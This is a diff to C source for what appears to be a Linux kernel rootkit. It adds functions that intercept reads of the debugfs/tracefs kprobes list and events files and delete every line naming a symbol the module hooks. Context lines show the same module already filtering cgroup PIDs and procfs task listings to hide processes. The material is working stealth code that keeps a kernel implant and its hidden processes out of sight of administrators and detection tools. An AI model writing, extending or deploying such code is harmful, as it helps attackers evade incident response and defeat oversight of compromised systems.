@@ -368,6 +368,146 @@ static notrace ssize_t filter_cgroup_pids(char __user *user_buf, ssize_t bytes_r
     return filtered_len;
 }
 
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+/* v8.12 (KP-L1): the kprobe backend's own footprint. On <4.17 every
+ * hook is a live kprobe, and debugfs/tracefs exposes the full list:
+ * /sys/kernel/{debug,tracing}/kprobes/list prints "addr k sym+off" for
+ * each probe (vfs_readlink, ctnetlink_dump_table, sys_read, ...) and
+ * kprobes/events lists the registered events. Filter those reads
+ * line-wise: drop any line whose symbol token is one we hook. Same
+ * observable as the >=4.17 kprobes/list token filter, which runs in
+ * the ftrace vfs_read path. GFP_ATOMIC + non-sleeping checks only —
+ * this runs in the sys_read kretprobe trampoline. */
+static notrace bool is_kprobes_node_file(struct file *file)
+{
+    const char *name, *parent;
+    struct super_block *sb;
+
+    if (!file || !file->f_path.dentry)
+        return false;
+    name = file->f_path.dentry->d_name.name;
+    if (!name)
+        return false;
+    if (strcmp(name, "list") != 0 && strcmp(name, "events") != 0 &&
+        strcmp(name, "blacklist") != 0 && strcmp(name, "touched") != 0)
+        return false;
+    {
+        struct dentry *p = file->f_path.dentry->d_parent;
+
+        parent = p ? p->d_name.name : NULL;
+        if (!parent || strcmp(parent, "kprobes") != 0)
+            return false;
+    }
+    sb = file->f_path.mnt ? file->f_path.mnt->mnt_sb : NULL;
+    if (!sb || !sb->s_type || !sb->s_type->name)
+        return false;
+    return strcmp(sb->s_type->name, "debugfs") == 0 ||
+           strcmp(sb->s_type->name, "tracefs") == 0;
+}
+
+static notrace bool kprobes_line_has_hook(const char *line)
+{
+    const char *tok;
+    char tmp[KSYM_NAME_LEN];
+    size_t tl;
+
+    tok = line;
+    while (*tok) {
+        while (*tok == ' ' || *tok == '\t')
+            tok++;
+        if (!*tok)
+            break;
+        tl = 0;
+        while (tok[tl] && tok[tl] != ' ' && tok[tl] != '\t' &&
+               tok[tl] != '\n' && tl + 1 < sizeof(tmp))
+            tl++;
+        if (tl > 0 && tl < sizeof(tmp)) {
+            memcpy(tmp, tok, tl);
+            tmp[tl] = '\0';
+            /* "sym+off/size [mod]" — strip the kallsyms decorations. */
+            if (sd_is_hooked_symbol(tmp))
+                return true;
+            {
+                char *plus = strchr(tmp, '+');
+
+                if (plus) {
+                    *plus = '\0';
+                    if (sd_is_hooked_symbol(tmp))
+                        return true;
+                }
+            }
+        }
+        tok += tl;
+        while (*tok && *tok != ' ' && *tok != '\t')
+            tok++;
+    }
+    return false;
+}
+
+static notrace ssize_t filter_kprobes_list_output(char __user *user_buf,
+                                                  ssize_t bytes_read)
+{
+    char *kernel_buf, *filtered_buf, *line_start, *line_end;
+    ssize_t filtered_len = 0;
+
+    if (bytes_read <= 0 || !user_buf)
+        return bytes_read;
+    if (bytes_read > MAX_CAP)
+        bytes_read = MAX_CAP;
+
+    kernel_buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
+    if (!kernel_buf)
+        return bytes_read;
+    if (copy_from_user(kernel_buf, user_buf, bytes_read)) {
+        kfree(kernel_buf);
+        return bytes_read;
+    }
+    kernel_buf[bytes_read] = '\0';
+
+    filtered_buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
+    if (!filtered_buf) {
+        kfree(kernel_buf);
+        return bytes_read;
+    }
+
+    line_start = kernel_buf;
+    while ((line_end = strchr(line_start, '\n'))) {
+        size_t line_len = line_end - line_start;
+        char saved = *line_end;
+
+        *line_end = '\0';
+        if (!kprobes_line_has_hook(line_start)) {
+            if (filtered_len + (ssize_t)line_len + 1 <= bytes_read) {
+                memcpy(filtered_buf + filtered_len, line_start, line_len);
+                filtered_len += line_len;
+                filtered_buf[filtered_len++] = '\n';
+            }
+        }
+        *line_end = saved;
+        line_start = line_end + 1;
+    }
+    if (*line_start && !kprobes_line_has_hook(line_start)) {
+        size_t line_len = strlen(line_start);
+
+        if (filtered_len + (ssize_t)line_len <= bytes_read) {
+            memcpy(filtered_buf + filtered_len, line_start, line_len);
+            filtered_len += line_len;
+        }
+    }
+
+    if (filtered_len != bytes_read &&
+        copy_to_user(user_buf, filtered_buf, filtered_len)) {
+        kfree(kernel_buf);
+        kfree(filtered_buf);
+        return bytes_read;
+    }
+    kfree(kernel_buf);
+    kfree(filtered_buf);
+    return filtered_len;
+}
+
+#endif /* <4.17: kprobes-list filter helpers */
+
 static notrace bool is_real_ftrace_enabled(struct file *file)
 {
     const char *name = NULL;
@@ -3074,6 +3214,13 @@ static int kret_read_ret(struct kretprobe_instance *ri,
     }
     if (hidden_count > 0 && is_procfs_file(file)) {
         new_len = filter_proc_json_tasks(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_kprobes_node_file(file)) {
+        new_len = filter_kprobes_list_output(d->buf, ret);
         fput(file);
         if (new_len >= 0 && new_len != ret)
             regs->ax = new_len;
